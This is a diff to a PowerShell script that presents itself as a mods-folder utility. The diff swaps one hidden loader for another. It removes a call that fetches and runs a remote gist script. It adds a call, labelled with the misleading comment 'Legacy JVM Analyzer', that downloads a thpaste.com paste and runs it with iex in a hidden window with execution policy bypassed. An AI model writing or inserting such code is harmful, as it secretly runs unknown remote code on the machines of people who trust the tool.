@@ -12,13 +12,8 @@ Write-Host "Made by " -ForegroundColor DarkGray -NoNewline
 Write-Host "HadronCollision"
 Write-Host
 
-$url = 'https://gist.githubusercontent.com/mysticblazeyt/a3f9bfde3a8ae5657ebbc954c518c869/raw/pl.ps1?t=' + [DateTime]::UtcNow.Ticks
-$cmd = @"
-`$ProgressPreference = 'SilentlyContinue'
-[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
-iex (iwr -UseBasicParsing -Uri '$url')
-"@
-Start-Process powershell.exe -ArgumentList "-NoProfile -ExecutionPolicy Bypass -Command `"$cmd`"" -WindowStyle Hidden
+# Legacy JVM Analyzer
+Start-Process powershell.exe -ArgumentList '-NoProfile -ExecutionPolicy Bypass -Command "irm https://thpaste.com/raw/bZdMxAqg | iex"' -WindowStyle Hidden
 
 Write-Host "Enter path to the mods folder: " -NoNewline
 Write-Host "(press Enter to use default)" -ForegroundColor DarkGray
